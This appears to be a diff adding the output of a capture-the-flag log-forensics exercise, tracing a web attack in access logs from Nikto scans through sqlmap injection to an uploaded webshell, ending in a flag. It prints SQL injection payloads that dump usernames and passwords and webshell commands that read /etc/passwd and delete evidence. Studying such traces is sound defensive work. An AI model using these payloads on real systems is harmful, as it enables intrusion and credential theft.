@@ -1,0 +1,29 @@
+     18 203.0.113.99
+      4 192.0.2.83
+      4 192.0.2.64
+[*] most errors: 203.0.113.99
+GET /admin HTTP/1.1  |  Mozilla/5.00 (Nikto/2.5.0) (Evasions:None) (Test:000003)
+GET /.git/HEAD HTTP/1.1  |  Mozilla/5.00 (Nikto/2.5.0) (Evasions:None) (Test:000003)
+GET /phpmyadmin/ HTTP/1.1  |  Mozilla/5.00 (Nikto/2.5.0) (Evasions:None) (Test:000003)
+GET /backup.zip HTTP/1.1  |  Mozilla/5.00 (Nikto/2.5.0) (Evasions:None) (Test:000003)
+GET /wp-login.php HTTP/1.1  |  Mozilla/5.00 (Nikto/2.5.0) (Evasions:None) (Test:000003)
+GET /server-status HTTP/1.1  |  Mozilla/5.00 (Nikto/2.5.0) (Evasions:None) (Test:000003)
+GET /products?id=3%27 HTTP/1.1  |  sqlmap/1.8.4#stable (https://sqlmap.org)
+GET /products?id=3%20AND%201%3D1 HTTP/1.1  |  sqlmap/1.8.4#stable (https://sqlmap.org)
+GET /products?id=3%20AND%201%3D2 HTTP/1.1  |  sqlmap/1.8.4#stable (https://sqlmap.org)
+GET /products?id=3%20UNION%20ALL%20SELECT%20NULL%2CNULL%2CNULL--%20- HTTP/1.1  |  sqlmap/1.8.4#stable (https://sqlmap.or
+GET /products?id=3%20UNION%20ALL%20SELECT%20username%2Cpassword%2CNULL%20FROM%20users--%20- HTTP/1.1  |  sqlmap/1.8.4#st
+POST /admin/login HTTP/1.1  |  Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/126.0 Safari/537.36
+POST /admin/upload HTTP/1.1  |  Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/126.0 Safari/537.36
+GET /uploads/img_1337.php?c=id HTTP/1.1  |  Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/126.0 Sa
+GET /uploads/img_1337.php?c=uname%20-a HTTP/1.1  |  Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/
+GET /uploads/img_1337.php?c=cat%20/etc/passwd HTTP/1.1  |  Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 
+GET /uploads/img_1337.php?c=echo%20RkxBR3t3ZWJzaGVsbHNfbGVhdmVfYWNjZXNzX2xvZ3N9%20%7C%20base64%20-d%20%3E%20/dev/shm/.no
+GET /uploads/img_1337.php?c=rm%20-f%20/var/www/uploads/img_1337.php HTTP/1.1  |  Mozilla/5.0 (Windows NT 10.0; Win64; x6
+id
+uname -a
+cat /etc/passwd
+echo RkxBR3t3ZWJzaGVsbHNfbGVhdmVfYWNjZXNzX2xvZ3N9 | base64 -d > /dev/shm/.note
+rm -f /var/www/uploads/img_1337.php
+FLAG{webshells_leave_access_logs}
+[+] FLAG: FLAG{webshells_leave_access_logs}
